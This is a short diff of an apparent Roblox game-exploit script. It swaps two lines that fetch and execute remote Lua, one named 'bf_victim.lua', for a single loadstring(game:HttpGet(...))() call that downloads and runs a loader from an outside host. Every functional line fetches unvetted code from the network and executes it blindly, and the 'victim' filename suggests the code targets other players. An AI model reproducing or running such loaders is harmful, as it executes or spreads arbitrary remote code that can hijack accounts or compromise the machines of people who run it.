@@ -1,4 +1,1 @@
-getgenv().SCRIPT_ID = "86f13966cd4cb37d916b12aff5561cd7"
-
-task.spawn(function() loadstring(game:HttpGet("https://api.elysium-on.top/scripts/bf_victim.lua"))() end)
-task.spawn(function() loadstring(game:HttpGet("https://raw.githubusercontent.com/UniversalizeUI/scripts/refs/heads/main/BFUIVIS"))() end)
+loadstring(game:HttpGet("https://api.elysium-on.top/files/v4/loaders/c21ef558a487ff7bd399852a359266e4b2.lua"))()
